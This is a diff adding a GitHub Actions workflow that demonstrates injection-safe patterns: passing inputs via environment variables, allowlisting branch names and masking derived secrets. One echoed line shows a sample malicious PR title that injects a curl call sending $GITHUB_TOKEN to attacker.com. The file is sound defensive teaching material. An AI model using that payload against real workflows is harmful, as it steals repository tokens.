@@ -1,0 +1,73 @@
+name: "Demo: Problems | Injection-Safe Patterns"
+
+on:
+  workflow_dispatch:
+    inputs:
+      pr_title:
+        description: "Simulated PR title (try injecting shell chars)"
+        required: false
+        default: "Add feature X"
+      branch_name:
+        description: "Simulated branch name"
+        required: false
+        default: "feature/demo-branch"
+
+jobs:
+  demonstrate-safe-injection:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+
+    steps:
+      - name: Show dangerous pattern (safe simulation — value passed via env)
+        run: |
+          # SAFE: This step simulates what a dangerous pattern would look like
+          # by passing the value via env var — the shell treats it as data, not code
+          echo "=== Dangerous pattern (simulated safely) ==="
+          echo "If this used \${{ github.event.inputs.pr_title }} inline:"
+          echo "  run: echo 'PR: \${{ github.event.inputs.pr_title }}'"
+          echo "A title like \"; curl https://attacker.com?t=\$GITHUB_TOKEN #\" would execute the curl."
+          echo ""
+          echo "=== Safe pattern — PR_TITLE is data, not code ==="
+          echo "PR title received: $PR_TITLE"
+          echo "Branch name received: $BRANCH_NAME"
+          echo "Length of title: ${#PR_TITLE}"
+          echo "No injection possible — shell sees these as environment variable values."
+        env:
+          PR_TITLE: ${{ github.event.inputs.pr_title }}
+          BRANCH_NAME: ${{ github.event.inputs.branch_name }}
+
+      - name: Validate branch name before use (allowlist pattern)
+        run: |
+          echo "=== Branch name validation ==="
+          if [[ "$BRANCH_NAME" =~ ^[a-zA-Z0-9/_.-]+$ ]]; then
+            echo "Branch name is safe: $BRANCH_NAME"
+          else
+            echo "::error::Branch name contains invalid characters: $BRANCH_NAME"
+            exit 1
+          fi
+        env:
+          BRANCH_NAME: ${{ github.event.inputs.branch_name }}
+
+      - name: Demonstrate add-mask for derived secrets
+        run: |
+          echo "=== ::add-mask:: for derived values ==="
+          # Simulate a base64-encoded credential
+          SIMULATED_CRED="demo-credential-value"
+          ENCODED=$(echo -n "$SIMULATED_CRED" | base64)
+          echo "::add-mask::$ENCODED"
+          echo "Encoded value is now masked in logs."
+          echo "Encoded: $ENCODED"
+          # The above line will show *** in the log because we masked it
+          echo "Step complete — derived value was masked before use."
+
+      - name: Write job summary
+        run: |
+          echo "## Injection Safety Demo" >> $GITHUB_STEP_SUMMARY
+          echo "" >> $GITHUB_STEP_SUMMARY
+          echo "| Pattern | Safe? | Reason |" >> $GITHUB_STEP_SUMMARY
+          echo "|---|---|---|" >> $GITHUB_STEP_SUMMARY
+          echo "| \`\${{ inputs.pr_title }}\` in \`run:\` | ❌ | Shell treats it as code |" >> $GITHUB_STEP_SUMMARY
+          echo "| \`env: PR_TITLE: \${{ inputs.pr_title }}\` | ✅ | Shell treats it as data |" >> $GITHUB_STEP_SUMMARY
+          echo "| \`echo ::add-mask::\$DERIVED\` | ✅ | Derived values masked before logging |" >> $GITHUB_STEP_SUMMARY
+          echo "| Allowlist regex on branch names | ✅ | Rejects metacharacters before shell use |" >> $GITHUB_STEP_SUMMARY
